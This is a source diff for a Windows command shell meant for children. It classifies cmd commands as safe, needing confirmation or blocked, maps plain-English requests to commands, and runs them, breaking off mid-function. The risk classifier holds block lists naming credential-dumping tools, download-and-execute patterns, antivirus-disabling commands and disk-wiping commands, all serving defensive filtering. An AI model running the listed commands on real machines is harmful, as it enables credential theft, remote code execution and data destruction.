@@ -1,0 +1,729 @@
+/// Fast local paths (raw cmd commands + instant intents), safety classification,
+/// and running commands in cmd.exe with captured output.
+namespace cmdkids
+
+@derive(std.Eq, Copy)
+pub enum RiskLevel {
+    Safe,
+    Confirm,
+    Block,
+}
+
+pub struct Risk {
+    level: RiskLevel,
+    reason: str,
+}
+
+@derive(std.Eq, Copy)
+pub enum ResolutionSource {
+    NoneSource,
+    RawExact,
+    RawAlias,
+    Instant,
+}
+
+pub struct Resolution {
+    matched: bool,
+    command: str,
+    source: ResolutionSource,
+    label: str,
+}
+
+pub struct RunResult {
+    command: str,
+    exit_code: i32,
+    output: str,
+    context: str,
+    cwd: str,
+    timed_out: bool,
+    spawn_error: str,
+    cleared: bool,
+    cd_changed: bool,
+    elapsed_ms: u64,
+}
+
+fn blank_resolution() -> Resolution {
+    Resolution { matched: false, command: "".clone(), source: ResolutionSource.NoneSource, label: "".clone() }
+}
+
+fn blank_run(command: str, cwd: str) -> RunResult {
+    RunResult {
+        command: command.clone(),
+        exit_code: -1i32,
+        output: "".clone(),
+        context: "".clone(),
+        cwd: cwd.clone(),
+        timed_out: false,
+        spawn_error: "".clone(),
+        cleared: false,
+        cd_changed: false,
+        elapsed_ms: 0u64,
+    }
+}
+
+fn make_resolution(command: str, source: ResolutionSource, label: str) -> Resolution {
+    Resolution { matched: true, command: command.clone(), source, label: label.clone() }
+}
+
+// ---------------------------------------------------------------------------
+// Safety
+// ---------------------------------------------------------------------------
+
+fn risk(level: RiskLevel, reason: str) -> Risk {
+    Risk { level, reason: reason.clone() }
+}
+
+fn in_list(t: str, items: [str]) -> bool {
+    for x in items {
+        if t == x { return true }
+    }
+    false
+}
+
+fn any_token(cmd: str, tokens: [str]) -> bool {
+    for t in tokens {
+        if has_cmd_token(cmd, t) { return true }
+    }
+    false
+}
+
+fn is_under_protected(cmd: str) -> bool {
+    has_any(cmd, ["c:\\windows", "c:/windows", "%windir%", "%systemroot%", "system32", "c:\\program files", "c:/program files", "%programfiles%", "\\boot\\", "\\system volume information"])
+}
+
+/// Classify a generated/raw cmd command as safe, confirmation-required, or blocked.
+pub fn classify_risk(command: str) -> Risk {
+    let low: str = std.text.lower(command).replace("\t", " ").replace("\r", " ").replace("\n", " ").clone()
+    let c: str = low.trim().clone()
+    let first: str = first_token(c)
+    let first_bare: str = first.replace(".exe", "").replace("@echo", "").clone()
+
+    // --- Hard blocks: things a kids' shell should never run, even after a "yes".
+    if first_bare == "format" || c.contains("format c:") || c.contains("format /") {
+        return risk(RiskLevel.Block, "formatting a drive is never allowed here")
+    }
+    if first_bare == "diskpart" || c.contains("diskpart ") {
+        return risk(RiskLevel.Block, "disk partitioning is never allowed here")
+    }
+    if first_bare == "bcdedit" || c.contains("bcdedit ") {
+        return risk(RiskLevel.Block, "changing boot settings is never allowed here")
+    }
+    if has_any(c, ["cipher /w", "vssadmin delete", "wbadmin delete", "wevtutil cl", "bootrec "]) {
+        return risk(RiskLevel.Block, "destroying recovery data or logs is never allowed here")
+    }
+    if has_any(c, ["set-mpfeature", "add-mppreference", "disableantispyware", "disableantivirus", "disablerealtimemonitoring", "windefend", "mpcmdrun -remove"]) {
+        return risk(RiskLevel.Block, "turning off security protection is never allowed here")
+    }
+    if c.contains("%0|%0") || c.contains(":(){") || c.contains("fork bomb") {
+        return risk(RiskLevel.Block, "fork bombs are never allowed here")
+    }
+    if has_any(c, ["mimikatz", "lsass", "ntds.dit", "reg save hklm", "reg save hk local", "procdump", "keylogger", "password dump", "sam database"]) {
+        return risk(RiskLevel.Block, "stealing passwords or credentials is never allowed here")
+    }
+    if has_any(c, ["net localgroup administrators", "net localgroup \"administrators\""]) && has_any(c, ["/add", "/delete", "/active:"]) {
+        return risk(RiskLevel.Block, "changing administrator accounts is never allowed here")
+    }
+    if c.contains("net user") && has_any(c, ["/add", "/delete", "/active:"]) {
+        return risk(RiskLevel.Block, "changing user accounts is never allowed here")
+    }
+    if c.contains("reg delete") && has_any(c, ["hklm", "hkey_local_machine", "hkey_classes_root", "hkcr"]) {
+        return risk(RiskLevel.Block, "deleting system registry keys is never allowed here")
+    }
+    if c.contains("sc delete") && has_any(c, ["windefend", "wscsvc", "securityhealth", "mpssvc", "sense", "wdnissvc"]) {
+        return risk(RiskLevel.Block, "removing security services is never allowed here")
+    }
+    // Download-and-execute patterns.
+    if c.contains("powershell") && has_any(c, ["-encodedcommand", " -enc ", " -e ", "invoke-expression", "downloadstring", "downloadfile", "invoke-webrequest", "invoke-restmethod", "start-bitstransfer", "frombase64string", " iex ", "iex(", "| iex", "|iex"]) {
+        return risk(RiskLevel.Block, "downloading and running hidden PowerShell code is never allowed here")
+    }
+    if has_any(c, ["| cmd", "|cmd", "| powershell", "|powershell", "| iex", "|iex", "&& cmd", "& cmd", "mshta http", "mshta https", "regsvr32 /s /u /i:http", "rundll32 javascript:", "bitsadmin /transfer", "certutil -urlcache", "certutil -decode", "wmic process call create"]) {
+        return risk(RiskLevel.Block, "downloading and running code is never allowed here")
+    }
+    // Recursive destruction aimed at the OS or a whole drive.
+    let destructive: bool = any_token(c, ["del", "erase", "rd", "rmdir", "remove-item", "rm", "ri", "rmtree", "deltree"])
+    if destructive && is_under_protected(c) {
+        return risk(RiskLevel.Block, "deleting Windows or system files is never allowed here")
+    }
+    let recursive: bool = c.contains(" /s") || c.contains("-recurse") || c.contains(" /mir") || c.contains("/purge")
+    if destructive && recursive && has_any(c, ["c:\\*", "c:/", "c:\\ ", "c:\\\"", "%systemdrive%", "%homedrive%", "\\*.*"] ) {
+        return risk(RiskLevel.Block, "recursively deleting a whole drive is never allowed here")
+    }
+    if destructive && (c.ends_with("c:\\") || c.ends_with("c:\\*") || c.contains("del /s /q c:")) {
+        return risk(RiskLevel.Block, "deleting a whole drive is never allowed here")
+    }
+    if has_any(c, ["takeown", "icacls", "cacls"]) && is_under_protected(c) {
+        return risk(RiskLevel.Block, "changing Windows file permissions is never allowed here")
+    }
+
+    // --- Confirmations: allowed with an explicit yes.
+    if destructive {
+        return risk(RiskLevel.Confirm, "this deletes files or folders")
+    }
+    if any_token(c, ["taskkill", "tskill", "stop-process", "kill"]) {
+        return risk(RiskLevel.Confirm, "this closes running programs")
+    }
+    if any_token(c, ["shutdown", "logoff", "restart-computer", "stop-computer"]) {
+        return risk(RiskLevel.Confirm, "this shuts down, restarts or logs off the computer")
+    }
+    if first_bare == "regedit" || (first_bare == "reg" && has_any(c, [" delete ", " add ", " import ", " restore ", " load ", " unload "])) {
+        return risk(RiskLevel.Confirm, "this changes the registry")
+    }
+    if first_bare == "reg" && !has_any(c, [" query ", " export "]) && c.len > 3u64 {
+        return risk(RiskLevel.Confirm, "this changes the registry")
+    }
+    if first_bare == "sc" && has_any(c, [" delete ", " create ", " config ", " stop ", " start ", " pause "]) {
+        return risk(RiskLevel.Confirm, "this changes Windows services")
+    }
+    if first_bare == "net" && !has_any(c, [" view", " help", " stats", " time", " config", " share", " use"]) {
+        return risk(RiskLevel.Confirm, "this changes accounts, shares or services")
+    }
+    if first_bare == "net" && has_any(c, [" /add", " /delete", " /active:", " stop ", " start ", " pause "]) {
+        return risk(RiskLevel.Confirm, "this changes accounts, shares or services")
+    }
+    if has_any(c, ["schtasks /create", "schtasks /delete", "schtasks /change", "schtasks /run", "schtasks /end"]) {
+        return risk(RiskLevel.Confirm, "this changes scheduled tasks")
+    }
+    if first_bare == "wmic" || first_bare == "wmic.exe" {
+        return risk(RiskLevel.Confirm, "WMI commands can change system settings")
+    }
+    if first_bare == "netsh" || first_bare == "netsh.exe" {
+        return risk(RiskLevel.Confirm, "this changes network settings")
+    }
+    if first_bare == "powercfg" && has_any(c, [" /change", " /set", " /hibernate", " /delete", " /restore"]) {
+        return risk(RiskLevel.Confirm, "this changes power settings")
+    }
+    if any_token(c, ["chkdsk", "sfc", "dism", "cleanmgr", "defrag", "bootrec"]) {
+        return risk(RiskLevel.Confirm, "this can take a long time or change system files")
+    }
+    if any_token(c, ["takeown", "icacls", "cacls"]) {
+        return risk(RiskLevel.Confirm, "this changes file permissions")
+    }
+    if first_bare == "attrib" && has_any(c, ["+s", "+h", "/s", "/d"]) {
+        return risk(RiskLevel.Confirm, "this changes file attributes")
+    }
+    if first_bare == "setx" {
+        return risk(RiskLevel.Confirm, "this permanently changes an environment variable")
+    }
+    if first_bare == "fsutil" && !has_any(c, ["fsinfo"]) {
+        return risk(RiskLevel.Confirm, "this changes disk settings")
+    }
+    if (first_bare == "xcopy" || first_bare == "robocopy") && has_any(c, [" /mir", " /purge", " /move"]) {
+        return risk(RiskLevel.Confirm, "this mirrors or moves files and can delete extras")
+    }
+    if first_bare == "ipconfig" && has_any(c, ["/release", "/renew", "/release6", "/renew6", "/flushdns", "/registerdns"]) {
+        return risk(RiskLevel.Confirm, "this changes network settings")
+    }
+    if first_bare == "runas" || first_bare == "msiexec" || first_bare == "wusa" || first_bare == "installutil" {
+        return risk(RiskLevel.Confirm, "this starts an installer or another user's program")
+    }
+    if first_bare == "powershell" || first_bare == "pwsh" {
+        let safe_probe: bool = has_any(c, ["get-psdrive -psprovider filesystem", "get-psdrive -psprovider 'filesystem'"])
+        if !safe_probe {
+            return risk(RiskLevel.Confirm, "this runs a PowerShell script")
+        }
+    }
+    if first_bare == "curl" && has_any(c, [" -o ", " -O ", "--output", " -T ", "--upload-file", " -d ", "--data", " -X post", " -X put", " -X delete"]) {
+        return risk(RiskLevel.Confirm, "this downloads or uploads data")
+    }
+    if first_bare == "taskkill" {
+        return risk(RiskLevel.Confirm, "this closes programs")
+    }
+    risk(RiskLevel.Safe, "".clone())
+}
+
+// ---------------------------------------------------------------------------
+// Fast local resolution: raw commands, unix-style aliases, instant intents
+// ---------------------------------------------------------------------------
+
+fn known_raw(prog: str) -> bool {
+    let p: str = std.text.lower(prog).replace(".exe", "").clone()
+    let cmds: [str] = [
+        "assoc", "attrib", "cd", "chdir", "chcp", "cls", "cmd", "color", "comp", "copy", "curl", "date", "del", "dir",
+        "driverquery", "echo", "erase", "fc", "find", "findstr", "for", "fsutil", "ftype", "getmac", "gpresult",
+        "hostname", "ipconfig", "logoff", "md", "mkdir", "more", "move", "net", "netsh", "nslookup", "path", "ping",
+        "popd", "powercfg", "prompt", "pushd", "rd", "reg", "ren", "rename", "rmdir", "robocopy", "runas", "sc",
+        "schtasks", "set", "setx", "sfc", "shutdown", "sort", "start", "subst", "systeminfo", "taskkill", "tasklist",
+        "time", "title", "tracert", "tree", "type", "ver", "verify", "vol", "where", "whoami", "wmic", "xcopy",
+        "powershell", "chkdsk", "cleanmgr", "cmdkey", "certutil", "msiexec", "wusa", "pause", "choice", "setlocal",
+        "endlocal", "shift", "goto", "call", "if", "rem", "exit", "break", "assoc", "openfiles", "query", "format", "diskpart", "bcdedit", "bootrec", "installutil",
+    ]
+    in_list(p, cmds)
+}
+
+fn raw_stopword(w: str) -> bool {
+    in_list(w, ["the", "a", "an", "my", "me", "please", "of", "for", "with", "is", "are", "am", "was", "were", "what", "whats", "where", "which", "how", "why", "who", "can", "could", "would", "should", "i", "you", "it", "this", "that", "these", "those", "to", "from", "into", "in", "on", "at", "about", "and", "or", "junk", "stuff", "something", "anything", "files", "file", "folder", "folders", "biggest", "largest", "oldest", "newest", "all", "some", "any"])
+}
+
+/// Conservative test for "the user typed a literal cmd command".
+pub fn looks_like_raw_command(input: str) -> bool {
+    let t: str = input.trim().clone()
+    if t.len() == 0u64 { return false }
+    if t.ends_with("?") { return false }
+    let low: str = std.text.lower(t)
+    if low.contains(" y/n") || low.contains("(y/n)") { return false }
+    let first: str = first_token(t)
+    if !known_raw(first) { return false }
+    let words: Vec<str> = std.text.split_whitespace(low)
+    for i in 1..words.len() {
+        if raw_stopword(words[i]) { return false }
+    }
+    // "start a ..." and similar are already caught by the stopword list. "echo" with a question word too.
+    true
+}
+
+/// Translate a few unix-style conveniences into cmd before running them directly.
+pub fn alias_raw_command(input: str) -> Option<str> {
+    let t: str = normalize_input(input)
+    let clean: str = input.trim().clone()
+    if t == "ls" || t == "ll" || t == "ls -l" || t == "ls -la" || t == "ls -al" || t == "la" {
+        return Option.Some("dir".clone())
+    }
+    if t == "pwd" { return Option.Some("cd".clone()) }
+    if t == "clear" || t == "clc" { return Option.Some("cls".clone()) }
+    if t == "cat" { return Option.Some("type".clone()) }
+    if ci_prefix(clean, "cat ") is .Some(rest) { return Option.Some("type ${rest}") }
+    if ci_prefix(clean, "rm ") is .Some(rest) { return Option.Some("del ${rest}") }
+    if ci_prefix(clean, "cp ") is .Some(rest) { return Option.Some("copy ${rest}") }
+    if ci_prefix(clean, "mv ") is .Some(rest) { return Option.Some("move ${rest}") }
+    if ci_prefix(clean, "mkdir -p ") is .Some(rest) { return Option.Some("mkdir ${rest}") }
+    Option.None
+}
+
+/// Strip a case-insensitive ASCII prefix, returning the trimmed remainder.
+pub fn ci_prefix(s: str, prefix: str) -> Option<str> {
+    let t: str = s.trim()
+    let low: str = std.text.lower(t)
+    let p: str = std.text.lower(prefix)
+    if low.starts_with(p) {
+        return Option.Some(t[p.len()..].trim().clone())
+    }
+    Option.None
+}
+
+fn trim_end_punct(s: str) -> str {
+    s.trim().trim_matches("?!.,;:").trim().clone()
+}
+
+fn instant(command: str, label: str) -> Option<Resolution> {
+    Option.Some(make_resolution(command, ResolutionSource.Instant, label))
+}
+
+/// Deterministic zero-latency translations for common plain-English requests.
+pub fn instant_intent(raw: str) -> Option<Resolution> {
+    let clean: str = strip_politeness(raw.trim())
+    let t: str = normalize_input(clean)
+    if t.len() == 0u64 { return Option.None }
+
+    // --- Listing and navigation
+    let list_phrases: [str] = ["list files", "list the files", "list all files", "show files", "show me the files", "show me files", "show files here", "show me what is in this folder", "show me what's in this folder", "what files are here", "what is in this folder", "what's in this folder", "whats in this folder", "what is here", "what's here", "show folder contents", "show me the folder contents", "list folder contents", "list directory", "list this directory", "show directory", "show this directory", "show everything here", "show me everything here", "what do i have here", "what's in here", "whats in here", "show folder", "list folder", "dir please"]
+    if in_list(t, list_phrases) { return instant("dir", "list files") }
+    if has_any(t, ["hidden"]) && (has_any(t, ["show", "list"]) || t.contains("files here") || t.contains("hidden files")) {
+        if has_word(t, "files") || has_word(t, "folder") || has_word(t, "everything") { return instant("dir /a", "list all files, including hidden ones") }
+    }
+    if in_list(t, ["where am i", "where am i now", "current folder", "current directory", "what folder am i in", "what directory am i in", "which folder am i in", "show current folder", "show my current folder", "show current directory", "show my location", "my location", "what is my current folder", "what's my current folder", "print working directory"]) {
+        return instant("cd", "show the current folder")
+    }
+    if in_list(t, ["clear screen", "clear the screen", "clean the screen", "clean my screen", "wipe the screen", "clear my screen", "clear terminal", "clear console", "clear the console"]) {
+        return instant("cls", "clear the screen")
+    }
+
+    // --- Date, time, identity, network, system
+    if in_list(t, ["what time is it", "what's the time", "whats the time", "what is the time", "current time", "show me the time", "show the time", "tell me the time", "time", "time now", "what time is it now"]) {
+        return instant("time /t", "show the current time")
+    }
+    if in_list(t, ["what's the date", "whats the date", "what is the date", "what is today's date", "what's today's date", "whats todays date", "today's date", "todays date", "what day is it", "what day is it today", "current date", "show me the date", "show the date", "date", "todays day"]) {
+        return instant("date /t", "show today's date")
+    }
+    if in_list(t, ["what's my ip", "whats my ip", "what is my ip", "what is my ip address", "what's my ip address", "whats my ip address", "show my ip", "show my ip address", "my ip", "my ip address", "ip address", "find my ip", "get my ip", "check my ip", "ipconfig"]) {
+        return instant("ipconfig | findstr /i \"IPv4 IPv6\"", "show your IP address")
+    }
+    if in_list(t, ["who am i", "whoami", "what's my username", "whats my username", "what is my username", "my username", "show my username", "what user am i", "current user", "which user am i"]) {
+        return instant("whoami", "show your username")
+    }
+    if in_list(t, ["what's my computer name", "whats my computer name", "what is my computer name", "computer name", "my computer name", "what's my pc name", "what is my pc name", "pc name", "hostname", "what is this computer called"]) {
+        return instant("hostname", "show this computer's name")
+    }
+    if in_list(t, ["what's running", "whats running", "what is running", "show running programs", "show me the running programs", "list running programs", "list running apps", "show running apps", "list processes", "show processes", "show me the processes", "what programs are running", "show task list", "task list", "what apps are open"]) {
+        return instant("tasklist", "list running programs")
+    }
+    if in_list(t, ["system info", "show system info", "show me system info", "system information", "about this computer", "show my computer specs", "computer specs", "pc specs", "my computer specs", "show pc specs", "what are my computer specs"]) {
+        return instant("systeminfo", "show system information")
+    }
+    if in_list(t, ["disk space", "free space", "show disk space", "how much space is left", "how much free space do i have", "how much disk space do i have", "how much space do i have", "check disk space", "show free space", "show my drives", "list drives", "what drives do i have"]) {
+        return instant("powershell -NoProfile -Command \"Get-PSDrive -PSProvider FileSystem | Format-Table Name,Used,Free -AutoSize\"", "show disk space")
+    }
+    if in_list(t, ["show path", "what is my path", "what's my path", "path", "show my path", "echo path", "show the path"]) {
+        return instant("echo %PATH%", "show the PATH variable")
+    }
+    if in_list(t, ["show environment variables", "list environment variables", "environment variables", "show env", "show env vars", "list env vars", "show all environment variables"]) {
+        return instant("set", "show environment variables")
+    }
+    if in_list(t, ["windows version", "show windows version", "what windows version do i have", "what version of windows do i have", "version", "ver", "os version"]) {
+        return instant("ver", "show the Windows version")
+    }
+
+    // --- Go to well-known places (cd persists)
+    let go_prefixes: [str] = ["go to ", "take me to ", "navigate to ", "switch to ", "change directory to ", "cd to ", "go into "]
+    for p in go_prefixes {
+        if ci_prefix(clean, p) is .Some(rest) {
+            let dest: str = trim_end_punct(rest)
+            let d: str = std.text.lower(dest)
+            if in_list(d, ["desktop", "my desktop", "the desktop"]) { return instant("cd /d \"%USERPROFILE%\\Desktop\"", "go to the Desktop folder") }
+            if in_list(d, ["documents", "document", "my documents", "the documents", "my documents folder"]) { return instant("cd /d \"%USERPROFILE%\\Documents\"", "go to the Documents folder") }
+            if in_list(d, ["downloads", "download", "my downloads", "the downloads", "my downloads folder"]) { return instant("cd /d \"%USERPROFILE%\\Downloads\"", "go to the Downloads folder") }
+            if in_list(d, ["pictures", "photos", "my pictures", "the pictures", "my pictures folder"]) { return instant("cd /d \"%USERPROFILE%\\Pictures\"", "go to the Pictures folder") }
+            if in_list(d, ["music", "my music", "the music", "my music folder"]) { return instant("cd /d \"%USERPROFILE%\\Music\"", "go to the Music folder") }
+            if in_list(d, ["videos", "my videos", "the videos", "my videos folder"]) { return instant("cd /d \"%USERPROFILE%\\Videos\"", "go to the Videos folder") }
+            if in_list(d, ["home", "my home", "my home folder", "user folder", "my user folder", "profile", "my profile"]) { return instant("cd /d \"%USERPROFILE%\"", "go to your home folder") }
+            if in_list(d, ["c drive", "c:", "c:\\", "the c drive", "local disk c"]) { return instant("cd /d C:\\", "go to the C: drive") }
+            if in_list(d, ["temp", "temp folder", "temporary folder", "the temp folder"]) { return instant("cd /d \"%TEMP%\"", "go to the temporary folder") }
+            if in_list(d, ["parent folder", "parent directory", "folder above", "one folder up", "up", "up one folder", "up a folder"]) { return instant("cd ..", "go up one folder") }
+            // go to folder <path>
+            if ci_prefix(rest, "folder ") is .Some(path) {
+                let safe: str = sanitize_for_quotes(trim_end_punct(path))
+                if safe.len > 0u64 { return instant("cd /d \"${safe}\"", "go to that folder") }
+            }
+            // "go to downloads" handled; "go to <path>" with a slash or colon is taken literally.
+            if dest.contains("\\") || dest.contains(":/") || dest.contains(":\\") || dest.starts_with("%") {
+                let safe2: str = sanitize_for_quotes(dest)
+                return instant("cd /d \"${safe2}\"", "go to that folder")
+            }
+            return Option.None
+        }
+    }
+    if in_list(t, ["go up", "up one folder", "up a folder", "parent folder", "parent directory", "go to parent folder", "go to parent directory", "cd ..", "one folder up"]) {
+        return instant("cd ..", "go up one folder")
+    }
+
+    // --- Open well-known folders and apps
+    if in_list(t, ["open this folder", "open the folder", "open current folder", "open the current folder", "open folder here", "open explorer", "open file explorer", "explorer", "open my files"]) {
+        return instant("start \"\" explorer .", "open this folder in File Explorer")
+    }
+    if in_list(t, ["open desktop folder", "open my desktop", "open desktop"]) {
+        return instant("start \"\" explorer \"%USERPROFILE%\\Desktop\"", "open the Desktop folder")
+    }
+    if in_list(t, ["open downloads folder", "open my downloads", "open downloads"]) {
+        return instant("start \"\" explorer \"%USERPROFILE%\\Downloads\"", "open the Downloads folder")
+    }
+    if in_list(t, ["open documents folder", "open my documents", "open documents"]) {
+        return instant("start \"\" explorer \"%USERPROFILE%\\Documents\"", "open the Documents folder")
+    }
+    let open_prefixes: [str] = ["open ", "launch ", "start the ", "start "]
+    for p in open_prefixes {
+        if ci_prefix(clean, p) is .Some(rest) {
+            let app: str = trim_end_punct(rest)
+            let a: str = std.text.lower(app)
+            if in_list(a, ["notepad", "text editor", "notepad app"]) { return instant("start \"\" notepad", "open Notepad") }
+            if in_list(a, ["calculator", "calc", "the calculator"]) { return instant("start \"\" calc", "open Calculator") }
+            if in_list(a, ["paint", "mspaint", "ms paint", "the paint app"]) { return instant("start \"\" mspaint", "open Paint") }
+            if in_list(a, ["task manager", "taskmanager", "taskmgr", "the task manager"]) { return instant("start \"\" taskmgr", "open Task Manager") }
+            if in_list(a, ["control panel", "controlpanel", "control", "the control panel"]) { return instant("start \"\" control", "open Control Panel") }
+            if in_list(a, ["settings", "windows settings", "the settings", "pc settings"]) { return instant("start \"\" ms-settings:", "open Windows Settings") }
+            if in_list(a, ["command prompt", "cmd", "another command prompt", "terminal", "console"]) { return instant("start \"\" cmd", "open a new Command Prompt window") }
+            if in_list(a, ["browser", "web browser", "the internet", "internet"]) { return instant("start \"\" https://www.google.com", "open the web browser") }
+            if in_list(a, ["google", "google.com"]) { return instant("start \"\" https://www.google.com", "open Google") }
+            if in_list(a, ["youtube", "youtube.com"]) { return instant("start \"\" https://www.youtube.com", "open YouTube") }
+            if in_list(a, ["bing", "bing.com"]) { return instant("start \"\" https://www.bing.com", "open Bing") }
+            if in_list(a, ["wikipedia", "wikipedia.org"]) { return instant("start \"\" https://www.wikipedia.org", "open Wikipedia") }
+            if in_list(a, ["github", "github.com"]) { return instant("start \"\" https://github.com", "open GitHub") }
+            return Option.None
+        }
+    }
+
+    // --- Create folders and empty files
+    let folder_prefixes: [str] = ["make a folder called ", "make a folder named ", "create a folder called ", "create a folder named ", "create a directory called ", "create a directory named ", "make a directory called ", "make a directory named ", "new folder called ", "new folder named ", "make folder ", "create folder ", "make a new folder called ", "make a new folder named ", "create a new folder called ", "create a new folder named "]
+    for p in folder_prefixes {
+        if ci_prefix(clean, p) is .Some(rest) {
+            let name: str = sanitize_for_quotes(trim_end_punct(rest))
+            if name.len > 0u64 { return instant("mkdir \"${name}\"", "create a folder") }
+        }
+    }
+    let file_prefixes: [str] = ["create a file called ", "create a file named ", "make a file called ", "make a file named ", "create an empty file called ", "create an empty file named ", "make a new file called ", "make a new file named ", "create empty file ", "make empty file ", "touch "]
+    for p in file_prefixes {
+        if ci_prefix(clean, p) is .Some(rest) {
+            let name2: str = sanitize_for_quotes(trim_end_punct(rest))
+            if name2.len > 0u64 { return instant("type nul > \"${name2}\"", "create an empty file") }
+        }
+    }
+
+    // --- "cd to <plain name>" falls back to a quoted folder
+    if ci_prefix(clean, "cd to ") is .Some(rest) {
+        let d2: str = trim_end_punct(rest)
+        if d2.len > 0u64 && !d2.contains(" ") && !d2.contains("\\") && !d2.starts_with("%") && !d2.contains(":") {
+            let safe: str = sanitize_for_quotes(d2)
+            return instant("cd /d \"${safe}\"", "go to that folder")
+        }
+    }
+    Option.None
+}
+
+/// Try all local fast paths. Returns None when the input should go to the model.
+pub fn resolve_fast(input: str, direct_commands: bool) -> Option<Resolution> {
+    if !direct_commands { return Option.None }
+    match instant_intent(input) {
+        .Some(r) => return Option.Some(r),
+        .None => (),
+    }
+    match alias_raw_command(input) {
+        .Some(c) => {
+            let r: Resolution = make_resolution(c, ResolutionSource.RawAlias, "shell shortcut")
+            return Option.Some(r)
+        },
+        .None => (),
+    }
+    if looks_like_raw_command(input) {
+        let r: Resolution = make_resolution(input.trim().clone(), ResolutionSource.RawExact, "")
+        return Option.Some(r)
+    }
+    Option.None
+}
+
+// ---------------------------------------------------------------------------
+// Executing commands
+// ---------------------------------------------------------------------------
+
+fn exit_code_of(e: std.sys.Exit) -> i32 {
+    match e {
+        std.sys.Exit.Code { code } => code.to_i32(),
+        _ => -1i32,
+    }
+}
+
+fn join_outputs(stdout: str, stderr: str) -> str {
+    let a: str = stdout.trim_end().clone()
+    let b: str = stderr.trim_end().clone()
+    if a.len == 0u64 { return b }
+    if b.len == 0u64 { return a }
+    let out: str = a
+    out.push("\n")
+    out.push(b)
+    out
+}
+
+/// Keep real output but cap what we send back to the model.
+pub fn context_output(output: str, max_chars: u64) -> str {
+    let t: str = output.trim_end().clone()
+    if t.len == 0u64 { return "(no output)".clone() }
+    clip(t, max_chars)
+}
+
+/// The synthetic message that feeds a command's real output back to the model next turn.
+pub fn result_context(command: str, exit_code: i32, output: str, cwd: str, timed_out: bool, spawn_error: str) -> str {
+    let b: std.bytes.Bytes = std.bytes.Bytes.with_capacity(512u64)
+    b.push_str("[cmd result]\nCommand: ")
+    b.push_str(command)
+    b.push_str("\nExit code: ${exit_code}\n")
+    if cwd.len > 0u64 {
+        b.push_str("Directory: ")
+        b.push_str(cwd)
+        b.push_str("\n")
+    }
+    if spawn_error.len > 0u64 {
+        b.push_str("Could not run: ")
+        b.push_str(spawn_error)
+        b.push_str("\n")
+    } else if timed_out {
+        b.push_str("The command timed out.\n")
+    }
+    b.push_str("Output:\n")
+    b.push_str(context_output(output, 5000u64))
+    try { b.to_str()? } catch { std.Malformed { .. } => "[cmd result]".clone() }
+}
+
+fn is_plain_cd(c: str) -> bool {
+    if !(first_word_is(c, "cd") || first_word_is(c, "chdir")) { return false }
+    !(c.contains("&") || c.contains("|") || c.contains(">") || c.contains("<"))
+}
+
+fn strip_cd_flag(target: str) -> str {
+    let t: str = target.trim().clone()
+    let low: str = std.text.lower(t)
+    if low.starts_with("/d ") {
+        return t[3u64..].trim().clone()
+    }
+    if low == "/d" { return "".clone() }
+    t
+}
+
+fn last_nonempty_line(s: str) -> str {
+    let lines: Vec<str> = s.lines()
+    let i: u64 = lines.len()
+    while i > 0u64 {
+        let idx: u64 = i - 1u64
+        let l: str = lines[idx].trim().clone()
+        if l.len > 0u64 { return l }
+        i = idx
+    }
+    "".clone()
+}
+
+fn finish_run(move r: RunResult, out: std.sys.Output, stderr_too: bool) -> RunResult {
+    r.exit_code = exit_code_of(out.status)
+    r.timed_out = out.timed_out
+    r.elapsed_ms = out.elapsed_ms
+    let err_text: str = if stderr_too { out.stderr.clone() } else { "".clone() }
+    r.output = join_outputs(out.stdout, err_text)
+    r.context = result_context(r.command, r.exit_code, r.output, r.cwd, r.timed_out, r.spawn_error)
+    r
+}
+
+/// Run one command in cmd.exe from `cwd`. Plain `cd` persists and `cls` clears the real screen.
+pub fn run_command(command_in: str, cwd: str, timeout_secs: u64) -> RunResult needs { std.sys.Process, std.sys.Env } {
+    let command: str = command_in.replace("\r", " ").replace("\n", " & ").trim().clone()
+    let r: RunResult = blank_run(command.clone(), cwd.clone())
+    if command.len == 0u64 {
+        r.spawn_error = "empty command"
+        r.context = result_context(command, -1i32, "", cwd, false, r.spawn_error)
+        return r
+    }
+
+    // cls: give the child our console handles so it clears the real screen.
+    if std.text.eq_ignore_ascii_case(command, "cls") || std.text.eq_ignore_ascii_case(command, "clear") {
+        let ccmd: std.sys.Command = std.sys.shell_command("cls")
+        ccmd.stdout = std.sys.Stream.Inherit
+        ccmd.stderr = std.sys.Stream.Inherit
+        let out: std.sys.Output = try {
+            std.sys.Process.run_status(ccmd)?
+        } catch {
+            std.sys.IoError { .. } => {
+                r.spawn_error = "could not start cmd.exe"
+                return r
+            },
+        }
+        let res: RunResult = blank_run("cls".clone(), cwd)
+        res.cleared = true
+        res.exit_code = exit_code_of(out.status)
+        res.output = "".clone()
+        res.context = "[cmd result]\nCommand: cls\nExit code: 0\nOutput:\n(screen cleared)"
+        return res
+    }
+
+    // Plain cd/chdir: resolve in a child cmd, then remember the resulting directory.
+    if is_plain_cd(command) {
+        let target: str = strip_cd_flag(rest_after_first(command))
+        if target.len == 0u64 {
+            r.exit_code = 0i32
+            let out_cwd: str = cwd.clone()
+            out_cwd.push("\r\n")
+            r.output = out_cwd
+            r.context = result_context(command, 0i32, cwd, cwd, false, "")
+            return r
+        }
+        let script: str = "cd /d ${target} & cd"
+        let ccmd: std.sys.Command = std.sys.shell_command(script)
+        std.sys.in_dir(mut ccmd, cwd)
+        ccmd.stdout = std.sys.Stream.Capture
+        ccmd.stderr = std.sys.Stream.Capture
+        std.sys.timeout(mut ccmd, timeout_secs * 1_000_000_000u64)
+        let out: std.sys.Output = try {
+            std.sys.Process.run_status(ccmd)?
+        } catch {
+            std.sys.IoError { .. } => {
+                r.spawn_error = "could not start cmd.exe"
+                r.context = result_context(command, -1i32, "", cwd, false, r.spawn_error)
+                return r
+            },
+        }
+        let res: RunResult = finish_run(move r, out, true)
+        if res.exit_code == 0i32 && !res.timed_out {
+            let new_cwd: str = last_nonempty_line(res.output)
+            let valid: bool = new_cwd.len >= 2u64 && (new_cwd.byte(1u64) == 58u8 || new_cwd.starts_with("\\\\"))
+            if valid {
+                res.cwd = new_cwd.clone()
+                res.cd_changed = true
+                let line: str = new_cwd.clone()
+                line.push("\r\n")
+                res.output = line
+                res.context = result_context(res.command, 0i32, "Changed directory to ${new_cwd}", new_cwd, false, "")
+                return res
+            }
+        }
+        return res
+    }
+
+    let ccmd: std.sys.Command = std.sys.shell_command(command)
+    std.sys.in_dir(mut ccmd, cwd)
+    ccmd.stdout = std.sys.Stream.Capture
+    ccmd.stderr = std.sys.Stream.Capture
+    std.sys.timeout(mut ccmd, timeout_secs * 1_000_000_000u64)
+    let out: std.sys.Output = try {
+        std.sys.Process.run_status(ccmd)?
